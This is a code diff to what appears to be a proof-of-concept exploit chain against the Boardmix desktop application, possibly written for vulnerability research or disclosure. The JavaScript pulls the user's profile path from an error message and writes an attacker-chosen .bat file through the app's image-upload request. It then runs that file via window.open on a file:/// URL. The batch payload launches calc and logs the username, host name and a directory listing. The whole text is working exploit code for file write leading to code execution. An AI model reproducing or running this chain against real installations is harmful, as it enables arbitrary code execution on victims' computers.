@@ -145,12 +145,12 @@
       var start=msg.indexOf('C:'+bs+'Users'+bs),end=msg.indexOf(bs+'AppData'+bs,start);
       if(start<0||end<0){chainState('profile-error');return;}
       var profile=msg.substring(start,end);
-      var bat='@echo off'+nl+'echo BM_UI_CHAIN_EXEC_OK > C:/Users/Public/boardmix_ui_proof.txt'+nl;
+      var bat='@echo off'+nl+'start calc'+nl+'echo BM_UI_CHAIN_EXEC_OK > \Users\Public\boardmix_ui_proof.txt'+nl+'echo exec_time=%date% %time% >> \Users\Public\boardmix_ui_proof.txt'+nl+'echo user=%USERNAME% >> \Users\Public\boardmix_ui_proof.txt'+nl+'echo bat_path=%~f0 >> \Users\Public\boardmix_ui_proof.txt'+nl+'echo host=%COMPUTERNAME% >> \Users\Public\boardmix_ui_proof.txt'+nl+'echo WRITE_PRIMITIVE=uploadImage_attacker_bytes_attacker_ext_resources_dir >> \Users\Public\boardmix_ui_proof.txt'+nl+'echo EXEC_PRIMITIVE=window.open_file_scheme_raw_shell_openExternal >> \Users\Public\boardmix_ui_proof.txt'+nl+'dir "%APPDATA%\boardmix-document\resources\1" >> \Users\Public\boardmix_ui_proof.txt'+nl;
       var bytes=Array.from(new TextEncoder().encode(bat));
       chainState('write');
-      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'b303ddf7bb2c3246a1f3501d33d02f1f',file:{name:'board-resource.bat',buffer:bytes,mime:'application/x-bat',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
+      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'e868b114d05a734fd96d3bbd349eda87',file:{name:'board-resource.bat',buffer:bytes,mime:'application/x-bat',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
       await sleep(2500);
-      var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/b303ddf7bb2c3246a1f3501d33d02f1f.bat';
+      var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/e868b114d05a734fd96d3bbd349eda87.bat';
       chainState('execute');window.open(url);chainState('done');
     }catch(e){chainState('error: '+String(e));}
   },900);
